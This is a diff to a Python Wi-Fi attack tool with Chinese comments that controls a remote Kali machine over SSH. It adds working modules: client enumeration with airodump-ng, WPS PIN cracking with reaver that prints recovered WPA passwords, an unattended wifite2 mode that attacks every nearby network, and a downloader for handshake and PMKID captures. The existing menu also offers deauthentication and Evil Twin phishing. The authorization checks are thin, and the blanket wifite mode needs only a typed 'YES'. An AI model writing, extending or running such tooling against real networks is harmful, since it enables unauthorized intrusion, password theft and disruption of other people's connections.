@@ -861,6 +861,86 @@ def count_clients(text, bssid):
     return total
 
 
+def list_clients(bssid, duration=8):
+    """扫描并列出目标网络下真实在线的客户端 MAC 列表。"""
+
+    mon = monitor_interface
+    if not mon:
+        print("  [错误] 没有监听网卡。")
+        return []
+
+    channel = selected_network.get("channel", "6")
+
+    rc, out = remote_root(
+        f"airodump-ng -c {channel} --bssid {bssid} "
+        f"--output-format csv -w {WORK_DIR}/clients_{bssid.replace(':', '')} "
+        f"--write-interval 1 {mon} & "
+        f"PID=$!; sleep {duration}; kill $PID 2>/dev/null; wait $PID 2>/dev/null; "
+        f"cat {WORK_DIR}/clients_{bssid.replace(':', '')}-01.csv 2>/dev/null"
+    )
+
+    clients = []
+    in_station = False
+
+    for raw in (out or "").splitlines():
+
+        line = raw.strip()
+
+        if line.startswith("Station MAC"):
+            in_station = True
+            continue
+
+        if not in_station or not line:
+            continue
+
+        parts = [p.strip() for p in line.split(",")]
+
+        if len(parts) < 6:
+            continue
+
+        if parts[5].upper() == bssid.upper():
+            clients.append(parts[0])
+
+    # 清理临时文件
+    remote_root(f"rm -f {WORK_DIR}/clients_{bssid.replace(':', '')}*")
+
+    return clients
+
+
+def show_clients():
+    """菜单入口：显示目标网络下的在线客户端列表。"""
+
+    if not ensure_ssh():
+        return
+
+    if not selected_network:
+        print("  请先选择目标网络。")
+        return
+
+    target = selected_network
+    bssid = target["bssid"]
+
+    print(f"\n  正在扫描 {target['ssid']} 下的客户端（8 秒）...")
+
+    clients = list_clients(bssid)
+
+    if not clients:
+        print("\n  未发现在线客户端。")
+        print("  可能原因：")
+        print("  1. 目标当前确实没有设备连接")
+        print("  2. 信号太弱，客户端管理帧收不到")
+        print("  3. 再试一次，等 10 秒")
+        return
+
+    rows = [[i + 1, mac] for i, mac in enumerate(clients)]
+    print(f"\n  发现 {len(clients)} 个在线客户端：\n")
+    render_table(["序号", "客户端 MAC"], rows, ["<", "<"])
+
+    # 自动更新到目标信息
+    target["clients"] = str(len(clients))
+    target["client_macs"] = clients
+
+
 def recover_wireless():
     """网卡卡死（一个 AP 都收不到）时自动重载驱动并重建监听网卡。"""
 
@@ -1519,6 +1599,195 @@ def attack_handshake():
 
 
 # =====================================================
+# 攻击模块 E：WPS PIN 破解 (reaver)
+# =====================================================
+
+def attack_wps():
+
+    if not require_authorized():
+        return
+
+    target = selected_network
+    bssid = target["bssid"]
+    channel = target["channel"]
+    mon = monitor_interface
+
+    print("\n========== WPS PIN 破解 ==========\n")
+    print("目标 SSID ：", target["ssid"])
+    print("目标 BSSID：", bssid)
+    print("信道      ：", channel)
+
+    # 先检查 reaver 是否安装
+    rc, out = remote_root("which reaver 2>/dev/null || echo MISSING")
+    if "MISSING" in out:
+        print("[提示] Kali 未安装 reaver，正在自动安装...")
+        remote_root("apt install -y reaver 2>&1 | tail -3", timeout=120)
+        rc, out = remote_root("which reaver 2>/dev/null || echo MISSING")
+        if "MISSING" in out:
+            print("[失败] reaver 安装失败，请手动执行：sudo apt install reaver")
+            return
+
+    # 先扫一下 WPS 状态
+    print("\n[1/3] 检测目标 WPS 状态...")
+    rc, out = remote_root(
+        f"wash -i {mon} -c {channel} 2>&1 | head -20"
+    )
+
+    if bssid.upper() not in (out or "").upper():
+        print("  目标未开启 WPS，或 wash 未检测到。")
+        print("  仍会尝试 reaver 直接连接（有些 AP 不广播 WPS 信息）。")
+        print("\n  wash 输出：")
+        print(out or "  (无输出)")
+    else:
+        print("  目标支持 WPS。")
+
+    duration = input("\n  运行时长（分钟）[15]：").strip() or "15"
+    try:
+        minutes = max(1, int(duration))
+    except ValueError:
+        minutes = 15
+
+    print(f"\n[2/3] 启动 reaver（{minutes} 分钟）...")
+    print("  reaver 会尝试所有常见 PIN，破解后直接显示 WPA 密码。")
+    print("  注意：部分路由器有 PIN 锁，多次失败后会停止响应。\n")
+
+    reaver_cmd = (
+        f"timeout {minutes * 60} reaver -i {mon} "
+        f"-b {bssid} -c {channel} -vv -L -N"
+    )
+
+    rc, out = remote_root(reaver_cmd, timeout=minutes * 60 + 30)
+
+    print("\n[3/3] reaver 输出：\n")
+    print((out or "")[-2000:])
+
+    # 解析结果
+    pin_found = re.search(r"PIN\s*:\s*(\d{4}\.\d{4})", out or "")
+    psk_found = re.search(r"WPA\s+PSK\s*:\s*(.+?)\s*$", out or "", re.M)
+
+    if psk_found:
+        password = psk_found.group(1).strip()
+        print("\n" + "=" * 60)
+        print("  WPS 破解成功！")
+        print(f"  SSID  ：{target['ssid']}")
+        print(f"  BSSID ：{bssid}")
+        print(f"  PIN   ：{pin_found.group(1) if pin_found else '未知'}")
+        print(f"  密码  ：{password}")
+        print("=" * 60)
+
+        attack_results["wps"] = {
+            "bssid": bssid,
+            "ssid": target["ssid"],
+            "pin": pin_found.group(1) if pin_found else None,
+            "password": password,
+            "time": now()
+        }
+    else:
+        print("\n  reaver 运行结束，未获取到密码。")
+        print("  可能原因：")
+        print("  1. 目标不支持 WPS 或已关闭")
+        print("  2. 路由器启用了 WPS PIN 锁（多次失败后拒绝连接）")
+        print("  3. 信号太弱，超时")
+        print("  4. 尝试更长时间或换 Pixie Dust 模式（加 -K 参数）")
+
+
+# =====================================================
+# 攻击模块 F：wifite2 全自动
+# =====================================================
+
+def attack_wifite():
+
+    global target_authorized
+
+    if not ssh_connected:
+        print("请先连接 Kali。")
+        return
+
+    if not monitor_interface:
+        print("监听网卡未就绪。")
+        return
+
+    if not target_authorized:
+        print("  [仅限自有网络或已获书面授权的测试范围]")
+        answer = input("  输入 YES 确认对周围网络进行全自动攻击：").strip()
+        if answer != "YES":
+            print("已取消。")
+            return
+        target_authorized = True
+
+    mon = monitor_interface
+
+    print("\n========== wifite2 全自动攻击 ==========\n")
+    print("wifite2 会自动扫描所有 WPA2/WPS 网络，")
+    print("轮流尝试：握手包抓取 -> PMKID -> WPS PIN。")
+    print("全程无人值守，破解到密码会自动保存。\n")
+
+    # 检查 wifite 是否安装
+    rc, out = remote_root("which wifite 2>/dev/null || echo MISSING")
+    if "MISSING" in out:
+        print("[提示] Kali 未安装 wifite2，正在自动安装...")
+        remote_root("apt install -y wifite 2>&1 | tail -3", timeout=120)
+        rc, out = remote_root("which wifite 2>/dev/null || echo MISSING")
+        if "MISSING" in out:
+            print("[失败] wifite2 安装失败，请手动执行：sudo apt install wifite")
+            return
+
+    wordlist = ensure_wordlist()
+    if not wordlist:
+        return
+
+    duration = input("\n  运行时长（分钟）[20]：").strip() or "20"
+    try:
+        minutes = max(1, int(duration))
+    except ValueError:
+        minutes = 20
+
+    print(f"\n  启动 wifite2（{minutes} 分钟）...")
+    print("  按 Ctrl+C 提前停止。\n")
+
+    wifite_cmd = (
+        f"timeout {minutes * 60} wifite "
+        f"-i {mon} "
+        f"-dict {wordlist} "
+        f"-kill "
+        f"-mac "
+        f"-wait 5 "
+        f"-pow 0 "
+        f"-nodes 5 "
+        f"-all 2>&1"
+    )
+
+    try:
+        rc, out = remote_root(wifite_cmd, timeout=minutes * 60 + 30)
+    except KeyboardInterrupt:
+        print("\n  用户中断。")
+        return
+
+    print("\n---------- wifite2 输出 ----------\n")
+    print((out or "")[-3000:])
+
+    # 解析破解结果
+    keys = re.findall(
+        r"((?:[0-9A-F]{2}:){5}[0-9A-F]{2}).*?key\s*[:=]\s*([^\s\n]+)",
+        out or "", re.I)
+
+    if keys:
+        print("\n" + "=" * 60)
+        print(f"  wifite2 破解到 {len(keys)} 个密码！")
+        for bssid, pwd in keys:
+            print(f"  {bssid}  ->  {pwd}")
+        print("=" * 60)
+
+        attack_results["wifite"] = {
+            "cracked": [{"bssid": b, "password": p} for b, p in keys],
+            "time": now()
+        }
+    else:
+        print("\n  wifite2 运行结束，本轮未破解到密码。")
+        print("  可以增加运行时间，或手动对特定目标用菜单 1/2/5。")
+
+
+# =====================================================
 # 攻击模块 C：PMKID 无客户端抓取
 # =====================================================
 
@@ -2107,6 +2376,63 @@ def export_report():
         print("导出失败：", exc)
 
 
+def download_captures():
+    """把 Kali 上的握手包 (.cap) / PMKID (.22000) 文件下载到本地。"""
+
+    if not ensure_ssh():
+        return
+
+    # 列出 Kali 上所有捕获文件
+    rc, out = remote_root(
+        f"find {WORK_DIR} -name '*.cap' -o -name '*.22000' -o -name '*.hc22000' 2>/dev/null "
+        f"| sort"
+    )
+
+    files = [x.strip() for x in (out or "").splitlines() if x.strip()]
+
+    if not files:
+        print("\n  Kali 上没有找到捕获文件（.cap / .22000）。")
+        print("  先跑握手包或 PMKID 抓取，产生文件后再来下载。")
+        return
+
+    rows = []
+    for i, f in enumerate(files):
+        rc, size = remote_root(f"ls -lh {f} 2>/dev/null | awk '{{print $5}}'")
+        rows.append([i + 1, os.path.basename(f), size.strip()])
+
+    print(f"\n  Kali 上找到 {len(files)} 个捕获文件：\n")
+    render_table(["序号", "文件名", "大小"], rows, ["<", "<", "<"])
+
+    print("\n  [a] 全部下载   [序号] 只下载指定文件   [回车] 取消")
+    choice = input("  选择：").strip().lower()
+
+    local_dir = os.path.join(os.path.dirname(os.path.abspath(__file__)),
+                             "captures")
+    os.makedirs(local_dir, exist_ok=True)
+
+    if choice == "a":
+        targets = files
+    elif choice.isdigit() and 1 <= int(choice) <= len(files):
+        targets = [files[int(choice) - 1]]
+    else:
+        print("  已取消。")
+        return
+
+    sftp = ssh_client.open_sftp()
+
+    for remote_path in targets:
+        local_path = os.path.join(local_dir, os.path.basename(remote_path))
+        try:
+            sftp.get(remote_path, local_path)
+            print(f"  [OK] {os.path.basename(remote_path)} -> {local_path}")
+        except Exception as exc:
+            print(f"  [失败] {os.path.basename(remote_path)}: {exc}")
+
+    sftp.close()
+
+    print(f"\n  文件保存在：{local_dir}")
+
+
 # =====================================================
 # 主菜单
 # =====================================================
@@ -2320,10 +2646,19 @@ ATTACK_ACTIONS = {
     "2": ("PMKID 抓取 + 字典爆破", "attack_pmkid"),
     "3": ("反认证断网（踢设备下线）", "attack_deauth"),
     "4": ("Evil Twin 钓鱼热点", "attack_evil_twin"),
+    "5": ("WPS PIN 破解", "attack_wps"),
+    "6": ("wifite2 全自动", "attack_wifite"),
 }
 
 
 def run_attack(choice):
+
+    # wifite2 全自动不需要手动选目标，自己扫所有网络
+    if choice == "6":
+        if not ensure_adapter_and_monitor():
+            return
+        globals()[ATTACK_ACTIONS[choice][1]]()
+        return
 
     if not prepare_target():
         return
@@ -2359,13 +2694,16 @@ def main():
 [2] PMKID 抓取 + 字典爆破
 [3] 反认证断网（踢设备下线）
 [4] Evil Twin 钓鱼热点
+[5] WPS PIN 破解（reaver）
+[6] wifite2 全自动（无人值守）
 
-[5] 只扫描附近 Wi-Fi
-[6] 切换无线网卡（默认自动用 USB 外接）
-[7] 退出监听模式并恢复网络
+[7] 只扫描附近 Wi-Fi
+[8] 切换无线网卡（默认自动用 USB 外接）
+[9] 退出监听模式并恢复网络
 
-[8] 查看钓鱼捕获结果
-[9] 导出报告
+[10] 查看钓鱼捕获结果
+[11] 下载捕获文件到本地（.cap / .22000）
+[12] 导出报告
 [0] 退出
 """)
 
@@ -2378,20 +2716,23 @@ def main():
         if choice in ATTACK_ACTIONS:
             run_attack(choice)
             pause()
-        elif choice == "5":
+        elif choice == "7":
             quick_scan()
             pause()
-        elif choice == "6":
+        elif choice == "8":
             switch_adapter()
             pause()
-        elif choice == "7":
+        elif choice == "9":
             if ensure_ssh():
                 stop_monitor_mode()
             pause()
-        elif choice == "8":
+        elif choice == "10":
             view_evil_results()
             pause()
-        elif choice == "9":
+        elif choice == "11":
+            download_captures()
+            pause()
+        elif choice == "12":
             export_report()
             pause()
         elif choice == "0":
